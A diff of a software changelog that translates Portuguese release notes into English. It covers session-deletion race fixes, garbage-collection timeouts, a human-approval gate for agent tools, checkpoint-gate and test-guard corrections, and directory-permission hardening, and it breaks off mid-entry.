@@ -4378,867 +4378,867 @@ attempted here (#462).
 
 ### Fixed
 
-- **`deleteSession` apagava a sessão que alguém tinha acabado de retomar.** A checagem de proteção
-  acontecia no topo da função; o controle então saía por até `registryTimeoutMs` (30s por padrão, e
-  `Infinity` é aceito) esperando a remoção no registry do chamador; só depois o transcript era
-  removido. Tudo concluído antes daquele `await` é um **snapshot**, e um usuário que retoma a sessão
-  durante a janela o torna falso — o arquivo era apagado assim mesmo e `SessionInUseError` nunca
-  disparava, que é exatamente o desfecho que esse erro existe para impedir.
+- **`deleteSession` deleted the session someone had just resumed.** The protection check
+  happened at the top of the function; control then left for up to `registryTimeoutMs` (30s by default, and
+  `Infinity` is accepted) waiting for removal in the caller's registry; only after that was the transcript
+  removed. Everything concluded before that `await` is a **snapshot**, and a user who resumes the session
+  during the window makes it false: the file was deleted anyway and `SessionInUseError` never
+  fired, which is exactly the outcome that error exists to prevent.
 
-  A disciplina já existia no irmão: a invariante 4 de `transcript-gc.ts` é *"the apply phase
-  re-checks — a plan is a snapshot, and between snapshot and delete a user can resume a session"*. O
-  caminho de sessão única pulava o que o caminho em lote trata como inegociável, e é o caminho que
-  não tem varredura posterior para notar o engano. Agora há re-checagem imediatamente antes do
+  The discipline already existed in the sibling: invariant 4 of `transcript-gc.ts` is *"the apply phase
+  re-checks — a plan is a snapshot, and between snapshot and delete a user can resume a session"*. The
+  single-session path skipped what the batch path treats as non-negotiable, and it is the path that
+  has no later sweep to notice the mistake. There is now a re-check immediately before the
   unlink.
 
-  Recusar depois da remoção no registry deixa o arquivo órfão — a direção **recuperável**, que a
-  própria função já escolhera na ordenação (o inverso, uma entrada apontando para transcript
-  inexistente, nada repara). Por isso `SessionInUseError` ganhou `registryRemoved`: sem ele o
-  chamador repetiria uma remoção já feita e leria o `false` ("não havia entrada") como falha.
+  Refusing after the registry removal leaves the file orphaned: the **recoverable** direction, which the
+  function itself had already chosen in its ordering (the inverse, an entry pointing to a nonexistent
+  transcript, nothing repairs). That is why `SessionInUseError` gained `registryRemoved`: without it the
+  caller would repeat a removal already done and read the `false` ("there was no entry") as a failure.
 
 ### Security
 
-- **Adotar `shouldAutoApprove` do framework alargaria, em silêncio, um gate de aprovação humana.**
-  `WRITE_SCOPED_TOOLS` nomeia três ferramentas (`apply_patch`, `edit_file`, `write_file`) e era o
-  **default** do modo `auto-edit`. O único consumidor real auto-aprova **uma** (`apply_patch`) e
-  registra duas (`chat.ts:272-273` registra também `edit_file`) — então deletar a cópia duplicada e
-  importar do framework faria `edit_file`, uma ferramenta viva e chamável pelo modelo, **parar de
-  exigir um humano**, como efeito colateral de remover duplicação.
+- **Adopting the framework's `shouldAutoApprove` would have silently widened a human approval gate.**
+  `WRITE_SCOPED_TOOLS` names three tools (`apply_patch`, `edit_file`, `write_file`) and was the
+  **default** for `auto-edit` mode. The only real consumer auto-approves **one** (`apply_patch`) and
+  registers two (`chat.ts:272-273` also registers `edit_file`), so deleting the duplicated copy and
+  importing from the framework would make `edit_file`, a live tool the model can call, **stop
+  requiring a human**, as a side effect of removing duplication.
 
-  A causa é conflar duas perguntas: *"esta ferramenta limita a própria escrita?"* é um **fato** sobre
-  as factories do SDK, e o framework pode respondê-lo; *"esta ferramenta pode rodar sem perguntar?"*
-  é **política do produto**, e o framework não sabe quais ferramentas o produto registrou nem sob
-  que nomes. `auto-edit` sem conjunto declarado agora **não aprova nada** — a mesma forma B-006 que
-  o módulo já aplica a postura de sandbox ("ausência de evidência não é evidência de confinamento"),
-  aplicada a nomes. `WRITE_SCOPED_TOOLS` continua exportado como catálogo, para o produto que quiser
-  passá-lo; passar é uma decisão, não uma herança.
+  The cause is conflating two questions: *"does this tool limit its own writes?"* is a **fact** about
+  the SDK factories, and the framework can answer it; *"may this tool run without asking?"*
+  is **product policy**, and the framework does not know which tools the product registered or under
+  which names. `auto-edit` with no declared set now **approves nothing**: the same B-006 shape
+  the module already applies to the sandbox posture ("absence of evidence is not evidence of confinement"),
+  applied to names. `WRITE_SCOPED_TOOLS` stays exported as a catalog, for the product that wants to
+  pass it; passing it is a decision, not an inheritance.
 
-  `WRITE_SCOPED_TOOLS` também virou imutável de fato, não só no tipo. `ReadonlySet` some em runtime,
-  e um `as Set<string>` num gate de aprovação alcançável por todo consumidor do pacote alargaria o
-  que auto-aprova em todo lugar, sem diff no módulo dono da regra. `Object.freeze` sozinho não
-  resolve — um `Set` guarda as entradas em slots internos, então congelar deixa `add` funcionando;
-  os mutadores precisam ser substituídos.
+  `WRITE_SCOPED_TOOLS` also became truly immutable, not just in the type. `ReadonlySet` vanishes at runtime,
+  and an `as Set<string>` on an approval gate reachable by every consumer of the package would widen
+  what auto-approves everywhere, with no diff in the module that owns the rule. `Object.freeze` alone does not
+  solve it: a `Set` keeps its entries in internal slots, so freezing leaves `add` working;
+  the mutators have to be replaced.
 
 ### Added
 
-- **`LivenessBudgetError` (`loopzero-agents/session`) — o orçamento agora tem que de fato limitar.**
-  `opts.budget` era atribuído sem validação, e `remaining -= 1` sobre `Infinity` continua `Infinity`:
-  todo guard `remaining <= 0` virava no-op e a varredura ficava ilimitada — exatamente o run de ~64M
-  syscalls que o módulo existe para impedir, reintroduzido pela porta da frente. Um valor não-inteiro
-  ou negativo é **recusado, não normalizado**, seguindo a invariante 1 do próprio pacote em
+- **`LivenessBudgetError` (`loopzero-agents/session`): the budget now has to actually limit.**
+  `opts.budget` was assigned without validation, and `remaining -= 1` on `Infinity` stays `Infinity`:
+  every `remaining <= 0` guard became a no-op and the sweep became unbounded, exactly the ~64M
+  syscall run the module exists to prevent, reintroduced through the front door. A non-integer
+  or negative value is **refused, not normalized**, following the package's own invariant 1 in
   `transcript-gc.ts`: *"clamping is the tempting behaviour and the dangerous one — an operator who
-  asked for a policy gets silently given a different one."* `0` continua válido e significa "não
-  gaste nada", devolvendo `undetermined` para todo projeto. A mensagem nomeia o valor recusado e o
-  dimensionamento medido (≥ 3N para N projetos, a 2,54 ops/projeto).
+  asked for a policy gets silently given a different one."* `0` stays valid and means "do not
+  spend anything", returning `undetermined` for every project. The message names the refused value and the
+  measured sizing (≥ 3N for N projects, at 2,54 ops/project).
 
-- **`classifyProjects` (`loopzero-agents/session`) — responde "o projeto por trás de
-  `projects/<encoded>/` ainda existe?" sem que cada produto escreva a busca de novo.** A pergunta é
-  difícil porque `encodeProjectDir(cwd)` é `cwd.replace(/[^a-zA-Z0-9]/g, '-')`: mão única e
-  muitos-para-um, então um nome de diretório não volta a ser um caminho — só pode ser *conferido*
-  contra candidatos. Quem guarda ou coleta transcripts precisa responder isso; a versão do consumidor
-  tem 188 linhas cuja própria docstring mediu 13.269 diretórios de projeto, ~3.200 caindo em busca no
-  filesystem e ~64M syscalls sem orçamento compartilhado.
+- **`classifyProjects` (`loopzero-agents/session`): answers "does the project behind
+  `projects/<encoded>/` still exist?" without every product writing the search again.** The question is
+  hard because `encodeProjectDir(cwd)` is `cwd.replace(/[^a-zA-Z0-9]/g, '-')`: one-way and
+  many-to-one, so a directory name does not turn back into a path; it can only be *checked*
+  against candidates. Whoever keeps or collects transcripts has to answer this; the consumer's version
+  has 188 lines whose own docstring measured 13,269 project directories, ~3,200 falling into a filesystem
+  search and ~64M syscalls with no shared budget.
 
-  Três propriedades sustentam a segurança do módulo, e **cada uma existe porque abrir mão dela
-  produziu, medidamente, apagar dado vivo**:
+  Three properties hold up the module's safety, and **each one exists because giving it up
+  measurably led to deleting live data**:
 
-  1. **O veredito é de três valores e `undetermined` não é um `dead` fraco.** O chamador APAGA em
-     `dead`. Orçamento gasto, diretório ilegível, enumeração que estourou — tudo vira `undetermined`,
-     porque apagar em "não deu para saber" é perda de dado e os dois erros não são simétricos.
-  2. **`FsSeam.exists` devolve `boolean | undefined`.** O terceiro estado está no *tipo de retorno*, e
-     não na prosa, porque é o único lugar onde quem escreve o adapter lê de fato. Uma assinatura
-     `=> boolean` convida ao `try { return existsSync(p) } catch { return false }` — que é exatamente
-     a cicatriz B-020 do consumidor, onde um cwd que existe mas não pode ser stat-ado (EACCES num pai
-     não-atravessável, ENOTDIR no meio do caminho, EMFILE numa varredura larga) era classificado DEAD.
-  3. **Todos os membros da classe de colisão são sondados, não o primeiro.** Como a codificação é
-     muitos-para-um, `encodeProjectDir(cwd) === name` estreita para uma CLASSE, nunca para um caminho
-     — `/home/op/my-app` e `/home/op/my/app` dividem um diretório de projeto. Primeiro-que-casar deixa
-     um registro condenar os demais, e transcripts são graváveis pelo usuário, então esse registro pode
-     ser **plantado**. Qualquer membro vivo agora dá `alive`; `dead` exige que todos estejam
-     definitivamente ausentes.
+  1. **The verdict has three values and `undetermined` is not a weak `dead`.** The caller DELETES on
+     `dead`. Budget spent, unreadable directory, enumeration that blew up: all of it becomes `undetermined`,
+     because deleting on "could not tell" is data loss and the two errors are not symmetric.
+  2. **`FsSeam.exists` returns `boolean | undefined`.** The third state is in the *return type*, and
+     not in prose, because that is the only place an adapter author actually reads. A
+     `=> boolean` signature invites `try { return existsSync(p) } catch { return false }`, which is exactly
+     the consumer's B-020 scar, where a cwd that exists but cannot be stat-ed (EACCES on a
+     non-traversable parent, ENOTDIR midway along the path, EMFILE on a wide sweep) was classified DEAD.
+  3. **Every member of the collision class is probed, not the first.** Since the encoding is
+     many-to-one, `encodeProjectDir(cwd) === name` narrows to a CLASS, never to a path:
+     `/home/op/my-app` and `/home/op/my/app` share a project directory. First-match lets
+     one record condemn the others, and transcripts are user-writable, so that record can
+     be **planted**. Any live member now yields `alive`; `dead` requires all of them to be
+     definitely absent.
 
-  **O orçamento é compartilhado pela varredura inteira, não por projeto** — um limite que reseta a
-  cada iteração não é limite, e foi o que produziu o número de 64M.
+  **The budget is shared by the whole sweep, not per project**: a limit that resets on
+  every iteration is no limit, and that is what produced the 64M number.
 
-  Medição que originou (1) e (2): em 2026-08-16, contra o `~/.loopzero/projects` de uma máquina real,
-  **6 de 6** diretórios de projeto existentes — incluindo este repositório, o SDK e o LoopCode —
-  voltaram `dead`. O módulo havia absorvido o *fallback* do consumidor (buscar numa lista de
-  candidatos) e descartado a *resposta*: o transcript grava o `cwd` em que foi escrito, e ler a
-  primeira linha resolve o projeto sem busca alguma — caminho que o consumidor mediu resolvendo 91 de
-  120 projetos amostrados. Nada disso chegou a um consumidor: `npm pack loopzero-agents@9.4.0`
-  publica o subpath `./session` mas não contém `classifyProjects` nem `FsSeam`, então isto entra como
-  export novo e não como quebra.
+  The measurement that led to (1) and (2): on 2026-08-16, against a real machine's `~/.loopzero/projects`,
+  **6 of 6** existing project directories (including this repository, the SDK and LoopCode)
+  came back `dead`. The module had absorbed the consumer's *fallback* (searching a list of
+  candidates) and discarded the *answer*: the transcript records the `cwd` it was written in, and reading the
+  first line resolves the project with no search at all, a path the consumer measured resolving 91 of
+  120 sampled projects. None of this reached a consumer: `npm pack loopzero-agents@9.4.0`
+  publishes the `./session` subpath but contains neither `classifyProjects` nor `FsSeam`, so this lands as a
+  new export and not as a break.
 
 ### Changed
 
-- BREAKING: `deleteSession` e `runTranscriptGC` (`loopzero-agents/session`) passaram a ser `async`.
-  O retorno vai de `T` para `Promise<T>`; quem chamava sem `await` lê `undefined` em vez do resultado
-  e estoura no primeiro acesso a campo — foi exatamente o que aconteceu com o comando
-  `loopzero agent sessions gc` deste próprio repo. A mudança é necessária: o único registry de agentes
-  do ecossistema é `Agent.delete(id): Promise<void>`, e a metade de registry da deleção só é
-  alcançável aguardando. Migração: adicione `await`.
-- BREAKING: `SessionRegistryRemoverError` mudou de aridade **e de significado**. Antes:
-  `constructor(sessionId)`, querendo dizer "você passou um thenable para uma costura síncrona".
-  Agora: `constructor(sessionId, timeoutMs)`, querendo dizer "o registry não respondeu a tempo". A
-  condição antiga deixou de existir, então um `catch` que dependia dela nunca mais dispara. A classe
-  também mudou de módulo (`session/gc/registry-remover.ts`) e continua re-exportada de
-  `session-lifecycle.ts`, então o caminho de import não quebra.
+- BREAKING: `deleteSession` and `runTranscriptGC` (`loopzero-agents/session`) are now `async`.
+  The return goes from `T` to `Promise<T>`; code that called them without `await` reads `undefined` instead of the result
+  and blows up on the first field access, which is exactly what happened to this repo's own
+  `loopzero agent sessions gc` command. The change is necessary: the only agent registry
+  in the ecosystem is `Agent.delete(id): Promise<void>`, and the registry half of deletion is only
+  reachable by awaiting. Migration: add `await`.
+- BREAKING: `SessionRegistryRemoverError` changed arity **and meaning**. Before:
+  `constructor(sessionId)`, meaning "you passed a thenable to a synchronous seam".
+  Now: `constructor(sessionId, timeoutMs)`, meaning "the registry did not answer in time". The
+  old condition no longer exists, so a `catch` that depended on it never fires again. The class
+  also moved module (`session/gc/registry-remover.ts`) and is still re-exported from
+  `session-lifecycle.ts`, so the import path does not break.
 
-  Ambas ficam sob `### Changed` começando com `BREAKING:` **de propósito**: `cycle-release.md`
-  § Bump-level derivation lê major apenas de um `### Removed` não-vazio ou de uma entrada em
-  `### Changed` que **comece** com essa palavra. A nota inline que existia antes (dentro de uma
-  entrada em `### Fixed`) derivaria **minor** — e 9.5.0 entraria sozinha em quem fixa `^9.4.0`,
-  levando junto uma quebra de assinatura (review F-dom-1/F-xval-2).
+  Both sit under `### Changed` starting with `BREAKING:` **on purpose**: `cycle-release.md`
+  § Bump-level derivation reads a major only from a non-empty `### Removed` or from a
+  `### Changed` entry that **starts** with that word. The inline note that existed before (inside a
+  `### Fixed` entry) would derive a **minor**, and 9.5.0 would flow automatically to anyone pinning `^9.4.0`,
+  bringing a signature break along (review F-dom-1/F-xval-2).
 
 ### Fixed
 
-- **O gate de checkpoint reprovava por colisão de ids entre planos diferentes.** Ele varria
-  `git log -n 500` sobre **toda** a história recente procurando tokens `T{N.M}` — e ids de task são
-  genéricos, então commits de outro plano (`99d5ec57` usando `T5.1`, `e3595b4b` usando `T5.2`)
-  reprovavam este. Qualquer repositório que rode mais de um plano colide. A varredura agora é
-  escopada em `base..HEAD` (default `origin/develop`), com fallback para a varredura ampla quando a
-  base não resolve — nunca para "nenhuma checagem", porque um gate que reporta limpo por não ter
-  conseguido olhar é pior do que um que exagera. Segundo defeito no mesmo check: uma task marcada
-  `blocked` **com razão** era tratada como esquecimento, então um commit que apenas *explica* o
-  bloqueio ("docs: why T5.0 is blocked") era lido como alegação de implementação. Isenta agora — e a
-  razão é obrigatória, porque `blocked` sem justificativa é exatamente o que um checkpoint velho
-  parece (review F-orch-1).
+- **The checkpoint gate failed on id collisions between different plans.** It scanned
+  `git log -n 500` over **all** recent history looking for `T{N.M}` tokens, and task ids are
+  generic, so commits from another plan (`99d5ec57` using `T5.1`, `e3595b4b` using `T5.2`)
+  failed this one. Any repository that runs more than one plan collides. The scan is now
+  scoped to `base..HEAD` (default `origin/develop`), with a fallback to the broad scan when the
+  base does not resolve, never to "no check", because a gate that reports clean because it could not
+  look is worse than one that overreacts. Second defect in the same check: a task marked
+  `blocked` **with a reason** was treated as forgotten, so a commit that only *explains* the
+  block ("docs: why T5.0 is blocked") was read as an implementation claim. It is exempt now, and the
+  reason is required, because `blocked` with no justification is exactly what a stale checkpoint
+  looks like (review F-orch-1).
 
-- **O guarda contra "run vazio" era ele próprio vazio.** `ci_refuses_a_mostly_skipped_run` existe
-  para impedir que uma execução onde tudo pulou passe como verde (EC-4, MUST-FIX). O comentário dele
-  afirmava "runs last by declaration order so `skipped` is populated"; o bloco meta é declarado ~30
-  linhas **acima** do primeiro bloco de lacuna, então ele executava em 2º de 33 contra uma lista
-  vazia — uma execução com as 12 lacunas puladas continuava reportando 33 passando. Passou para
-  `afterAll`, que não depende de ordem alguma, e a regra virou módulo próprio com teste direto:
-  verificar um guarda raciocinando sobre onde ele está no arquivo foi exatamente o que falhou.
-  Provado empiricamente — com `dist` removido e `CI=1` ele agora falha nomeando as lacunas não
-  verificadas (review F-tests-1).
+- **The guard against an "empty run" was itself empty.** `ci_refuses_a_mostly_skipped_run` exists
+  to keep a run where everything skipped from passing as green (EC-4, MUST-FIX). Its comment
+  claimed "runs last by declaration order so `skipped` is populated"; the meta block is declared ~30
+  lines **above** the first gap block, so it ran 2nd of 33 against an empty
+  list: a run with all 12 gaps skipped kept reporting 33 passing. It moved to
+  `afterAll`, which depends on no order at all, and the rule became its own module with a direct test:
+  verifying a guard by reasoning about where it sits in the file was exactly what failed.
+  Proven empirically: with `dist` removed and `CI=1` it now fails naming the unverified
+  gaps (review F-tests-1).
 
-- **A métrica da Goal deste plano não existia, e um número de outro plano ocupava o lugar dela.** A
-  Goal diz "17/17 asserções de fechamento" apontando para `crossval-gaps.test.ts` — que é o registro
-  do plano **antecessor**: declara `G1..G12`, afirma `toHaveLength(12)`, e nenhuma asserção dele
-  cobre uma linha da Coverage Matrix deste plano. O resumo de implementação reportou "33/33" daquele
-  arquivo como se fosse esta métrica (33 = os 12 blocos antigos mais sub-asserções). Número real,
-  medindo coisa real, ocupando o lugar de uma alegação que ninguém tinha verificado.
-  `tests/integration/crossval-4-6-closure.test.ts` passa a ser o registro deste plano: 17 linhas
-  (20 da matriz − 2 diferidas − 1 duplicata), das quais **11 executam e 6 declaram `blockedBy` e
-  pulam alto**. Um registro que descartasse as 6 em silêncio reportaria nota melhor por ter testado
-  menos — que é exatamente como quatro linhas do plano anterior ficaram erradas (review F-xval-1).
-- **A lacuna 28 continuava aberta com a task marcada fechada.** A linha diz "`applyPosture`
-  inalcançável por qualquer superfície" e a resolução declarada é "uma implementação, alcançável".
-  T2.1 entregou a metade que uma TUI pergunta por evento (`shouldAutoApprove`) e deixou esta ausente;
-  o tipo cruzava a fronteira e a aplicação não — a mesma forma que o gate de invenção do T4.1 existe
-  para pegar. Agora exportada como **valor** em `loopzero-agents/bridge` (review F-xval-1, gap 28).
+- **This plan's Goal metric did not exist, and a number from another plan was sitting in its place.** The
+  Goal says "17/17 closure assertions" pointing to `crossval-gaps.test.ts`, which is the register
+  of the **predecessor** plan: it declares `G1..G12`, asserts `toHaveLength(12)`, and none of its assertions
+  covers a row of this plan's Coverage Matrix. The implementation summary reported "33/33" from that
+  file as if it were this metric (33 = the 12 old blocks plus sub-assertions). A real number,
+  measuring a real thing, sitting in the place of a claim nobody had verified.
+  `tests/integration/crossval-4-6-closure.test.ts` becomes this plan's register: 17 rows
+  (20 from the matrix − 2 deferred − 1 duplicate), of which **11 run and 6 declare `blockedBy` and
+  skip loudly**. A register that silently dropped the 6 would report a better score for having tested
+  less, which is exactly how four rows of the previous plan ended up wrong (review F-xval-1).
+- **Gap 28 was still open with the task marked closed.** The row says "`applyPosture`
+  unreachable from any surface" and the declared resolution is "one implementation, reachable".
+  T2.1 delivered the half a TUI asks per event (`shouldAutoApprove`) and left this one missing;
+  the type crossed the boundary and the application did not, the same shape T4.1's invention gate exists
+  to catch. Now exported as a **value** in `loopzero-agents/bridge` (review F-xval-1, gap 28).
 
-- **O limite que impedia o GC de travar era opt-in, e ninguém optava.** `registryTimeoutMs` era
-  opcional sem default e **zero call sites de produção** o passavam — então o comportamento enviado
-  era, byte a byte, o travamento que a correção anterior alegava ter fechado, enquanto
-  `session-lifecycle.ts` afirmava a garantia sem condição alguma. Pior: o teste que "provava" o
-  default usava um remover **síncrono**, um input incapaz de travar, e portanto fixava o bug como
-  contrato. O default agora é limitado (`DEFAULT_REGISTRY_TIMEOUT_MS`, 30s); ilimitado continua
-  alcançável passando um valor não-finito, mas precisa ser **pedido**. A direção da falha é segura
-  por construção: no timeout o transcript é mantido, e arquivo órfão a próxima varredura coleta —
-  entrada de registry apontando para transcript apagado, nada repara (review F-dom-3/concurrency).
+- **The limit that kept GC from hanging was opt-in, and nobody opted in.** `registryTimeoutMs` was
+  optional with no default and **zero production call sites** passed it, so the shipped behavior
+  was, byte for byte, the hang the previous fix claimed to have closed, while
+  `session-lifecycle.ts` asserted the guarantee unconditionally. Worse: the test that "proved" the
+  default used a **synchronous** remover, an input incapable of hanging, and therefore pinned the bug as
+  the contract. The default is now bounded (`DEFAULT_REGISTRY_TIMEOUT_MS`, 30s); unbounded stays
+  reachable by passing a non-finite value, but it has to be **asked for**. The failure direction is safe
+  by construction: on timeout the transcript is kept, and an orphan file is collected by the next sweep,
+  while a registry entry pointing to a deleted transcript is repaired by nothing (review F-dom-3/concurrency).
 
-- **O comando `loopzero agent sessions gc` quebrava em runtime, e o typecheck dizia que estava tudo
-  bem.** T2.2 tornou `runTranscriptGC` assíncrona e o único consumidor de produção no repo continuou
-  chamando-a sem `await`: `result.removed` era `undefined` num Promise e o comando estourava antes de
-  imprimir qualquer coisa. O `pnpm typecheck` passava porque `packages/agents/dist/session.d.ts` era
-  um dia mais velho que o fonte e ainda declarava o retorno **síncrono** — a workspace inteira era
-  tipada contra código que ninguém executa. Os testes existentes não pegaram porque cobriam só
-  `formatGcPlan`, a função pura, com objetos montados à mão; nada chamava `sessionsGcCommand`, que é
-  onde a costura vive. Corrigido o `await`. Quanto ao falso verde: a primeira tentativa foi fazer o
-  `typecheck` construir antes de tipar, e isso se mostrou pesado demais — rodando junto com cobertura
-  dentro do `run_validation`, o processo foi morto pelo watchdog de memória desta máquina. O custo foi
-  para onde pertence: `check:all` (gate pré-merge, raro) constrói primeiro, e o `run_validation`
-  ganhou `dist_freshness`, que custa alguns `stat` e reprova o handoff quando as declarações
-  construídas são mais velhas que o fonte. Fora do handoff, fonte editada e não reconstruída é estado
-  normal de desenvolvimento; no handoff significa que o relatório prestes a ser acreditado descreve os
-  tipos errados (review F-wire-1).
+- **The `loopzero agent sessions gc` command broke at runtime, and the typecheck said everything was
+  fine.** T2.2 made `runTranscriptGC` asynchronous and the only production consumer in the repo kept
+  calling it without `await`: `result.removed` was `undefined` on a Promise and the command blew up before
+  printing anything. `pnpm typecheck` passed because `packages/agents/dist/session.d.ts` was
+  a day older than the source and still declared a **synchronous** return: the whole workspace was
+  typed against code nobody runs. The existing tests did not catch it because they only covered
+  `formatGcPlan`, the pure function, with hand-built objects; nothing called `sessionsGcCommand`, which is
+  where the seam lives. The `await` is fixed. As for the false green: the first attempt was to make
+  `typecheck` build before type-checking, and that proved too heavy: running together with coverage
+  inside `run_validation`, the process was killed by this machine's memory watchdog. The cost went
+  where it belongs: `check:all` (the pre-merge gate, rare) builds first, and `run_validation`
+  gained `dist_freshness`, which costs a few `stat` calls and fails the handoff when the built
+  declarations are older than the source. Outside the handoff, edited and unrebuilt source is a normal
+  development state; at the handoff it means the report about to be believed describes the
+  wrong types (review F-wire-1).
 
-- **Um registry que não respondia travava a varredura inteira de GC.** T2.2 deu a `deleteSession` um
-  limite de tempo no remover e deixou `runTranscriptGC` com um `await` nu. A consequência não era
-  estilística: um remover que nunca resolve pendurava a varredura indefinidamente — não uma sessão,
-  todas as sessões depois dela, sem erro, sem timeout e sem saída. O caminho de sessão única já era
-  testado exatamente contra isso; o caminho que roda desacompanhado sobre um projeto inteiro, não.
-  O plano nomeava o helper compartilhado (`session/gc/registry-remover.ts`) e a primeira
-  implementação o pulou — uma regra em dois call sites, e o que ninguém observava era o que
-  importava (G12). Os dois passam agora pelo mesmo `awaitRegistryRemoval`; o limite continua opt-in,
-  então quem nunca passou `registryTimeoutMs` recebe exatamente o que tinha
+- **A registry that did not answer hung the whole GC sweep.** T2.2 gave `deleteSession` a
+  time limit on the remover and left `runTranscriptGC` with a bare `await`. The consequence was not
+  stylistic: a remover that never resolves hung the sweep indefinitely, not one session,
+  every session after it, with no error, no timeout and no output. The single-session path was already
+  tested against exactly this; the path that runs unattended over a whole project was not.
+  The plan named the shared helper (`session/gc/registry-remover.ts`) and the first
+  implementation skipped it: one rule in two call sites, and the one nobody was watching was the one that
+  mattered (G12). Both now go through the same `awaitRegistryRemoval`; the limit stays opt-in,
+  so anyone who never passed `registryTimeoutMs` gets exactly what they had
   (crossval-4-6-absorption T2.2, follow-up).
 
-- **O gate de checkpoint acusava de fabricação um SHA que ele só não conseguia ver.** Um plano pode
-  legitimamente abranger dois repositórios — este abrange, e as seções `Files to edit` dele nomeiam
-  `../loopzero-sdk/` explicitamente. Quando o commit inteiro de uma task caía no irmão,
-  `check_checkpoint_consistency` reportava *"fabricated or stale SHA"*: o SHA era real, e o que
-  faltava era onde procurar. Uma task agora pode declarar `repo`, e o SHA é verificado **lá** — o que
-  verifica mais, não menos. Não é escapatória: um `repo` que não é repositório, que não existe, ou que
-  não contém o commit falha exatamente como um SHA local ruim, e os quatro testes que cobrem essas
-  saídas já passavam antes da mudança (crossval-4-6-absorption, fronteira da fase 2).
-- **O índice mandava reimplementar um fluxo OAuth que já existia.** A linha "MCP OAuth client flow"
-  dizia *"no implementation in `packages/`"*, e quem lê isso e precisa conectar num MCP server remoto
-  escreve PKCE (RFC 7636) à mão. As 286 linhas testadas existiam em `internal/mcp/oauth.ts` do SDK,
-  sem export — *"implementado, não publicado"* é um problema muito mais barato do que *"não
-  implementado"*, e o índice prescrevia o caro. O SDK ganhou o barrel `loopzero-sdk/mcp-auth`; a linha
-  agora diz a verdade e sai de "Honest gaps" quando uma versão publicada carregar o subpath
+- **The checkpoint gate accused of fabrication a SHA it simply could not see.** A plan can
+  legitimately span two repositories (this one does, and its `Files to edit` sections name
+  `../loopzero-sdk/` explicitly). When a task's entire commit landed in the sibling,
+  `check_checkpoint_consistency` reported *"fabricated or stale SHA"*: the SHA was real, and what was
+  missing was where to look. A task can now declare `repo`, and the SHA is verified **there**, which
+  verifies more, not less. It is not a way out: a `repo` that is not a repository, that does not exist, or that
+  does not contain the commit fails exactly like a bad local SHA, and the four tests covering those
+  outcomes already passed before the change (crossval-4-6-absorption, phase 2 boundary).
+- **The index told people to reimplement an OAuth flow that already existed.** The "MCP OAuth client flow" row
+  said *"no implementation in `packages/`"*, and whoever reads that and needs to connect to a remote MCP server
+  writes PKCE (RFC 7636) by hand. The 286 tested lines existed in the SDK's `internal/mcp/oauth.ts`,
+  without an export: *"implemented, not published"* is a much cheaper problem than *"not
+  implemented"*, and the index prescribed the expensive one. The SDK gained the `loopzero-sdk/mcp-auth` barrel; the row
+  now tells the truth and leaves "Honest gaps" when a published version carries the subpath
   (crossval-4-6-absorption T1.3).
-- **Dois diretórios sob a raiz de transcripts nasciam graváveis por terceiros.** `recordProjectDir`
-  e `persistSessionId` criavam suas pastas com um `mkdirSync` recursivo nu, que herda a umask: sob
-  `umask 002` nasciam `0775`. É a mesma árvore `~/.loopzero` que `assertSecureModes` recusa quando é
-  gravável por outros — porque essa árvore decide quais comandos podem rodar. A checagem estava certa;
-  o layout é que produzia a forma que ela rejeita, dependendo de quem criasse o diretório primeiro.
-  Ambos passam agora pelo `ensureSecureDir` que o pacote já tinha, que além do modo de criação
-  **repara** um diretório deixado frouxo por outro processo — o caso que um argumento `mode:` não
-  alcança. Reparo só na folha: `assertSecureModes` lê exatamente um diretório, e subir a árvore em
-  direção ao `$HOME` seria bem mais do que a checagem pede (crossval-4-6-absorption T2.4).
-- **O índice de capacidades mandava importar dois símbolos que não existem.** As duas primeiras
-  linhas de `wiki/capability-index.md` — a primeira coisa que alguém lê sobre como começar — pediam
-  `agent` e `tool`. A API é `AgentBuilder.create` e `Tool.create`. O teste que existia para impedir
-  isso comparava substring, então `agent` casava em `agentHandle` e na própria string
-  `loopzero-agents`; todo símbolo de nome curto estava desguardado. O guarda agora resolve `export *`
-  um hop, sem o que ele reporta ausência FALSA para os 38 nomes que os cinco forwards repassam
+- **Two directories under the transcripts root were born writable by others.** `recordProjectDir`
+  and `persistSessionId` created their folders with a bare recursive `mkdirSync`, which inherits the umask: under
+  `umask 002` they were born `0775`. It is the same `~/.loopzero` tree that `assertSecureModes` refuses when it is
+  writable by others, because that tree decides which commands may run. The check was right;
+  it was the layout that produced the shape it rejects, depending on who created the directory first.
+  Both now go through the `ensureSecureDir` the package already had, which besides the creation mode
+  **repairs** a directory left loose by another process, the case a `mode:` argument does not
+  reach. Repair only at the leaf: `assertSecureModes` reads exactly one directory, and walking up the tree
+  toward `$HOME` would be far more than the check asks for (crossval-4-6-absorption T2.4).
+- **The capability index told people to import two symbols that do not exist.** The first two
+  rows of `wiki/capability-index.md` (the first thing someone reads about how to get started) asked for
+  `agent` and `tool`. The API is `AgentBuilder.create` and `Tool.create`. The test that existed to prevent
+  this compared substrings, so `agent` matched in `agentHandle` and in the string
+  `loopzero-agents` itself; every short-named symbol was unguarded. The guard now resolves `export *`
+  one hop, without which it reports FALSE absence for the 38 names the five forwards pass along
   (crossval-4-6-absorption T0.1).
-- **Duas linhas de "Honest gaps" descreviam lacunas já fechadas.** `PermissionStore` e a config
-  layering foram entregues e continuavam listadas como pendentes, mandando quem lê construir o que já
-  existe. Saíram para a tabela de capacidades. A asserção inversa agora cobre essa direção — e isenta
-  linhas que se declaram type-only, para não pressionar a remoção de uma linha honesta (T0.1).
+- **Two "Honest gaps" rows described gaps that were already closed.** `PermissionStore` and config
+  layering had shipped and were still listed as pending, telling the reader to build what already
+  exists. They moved to the capability table. The inverse assertion now covers that direction, and exempts
+  rows that declare themselves type-only, so as not to push for removing an honest row (T0.1).
 
 ### Added
 
-- **A afirmação de fronteira fechada era falsa em 25 subpaths, e agora diz o que foi medido.**
-  `packages/agents/src/index.ts` declarava que "o consumidor importa ZERO `loopzero-sdk*` direto".
-  Medido contra o SDK consumido (4.52.1): 25 subpaths publicados não têm porta nenhuma nesta camada,
-  e outros 5 têm cobertura parcial. Uma fronteira documentada como fechada e mensuravelmente aberta é
-  pior do que uma documentada como parcial — o consumidor lê a afirmação e para de procurar, que é
-  exatamente como alguém acaba reconstruindo o que já existe. `check-surface-parity.mjs` não
-  conseguia ver isso, e não por descuido: ele compara subpaths que os dois pacotes publicam com o
-  **mesmo nome**, e um subpath sem porta aqui não tem nome para comparar.
-  `scripts/lib/boundary-decisions.mjs` registra uma decisão escrita por subpath sem porta, com a
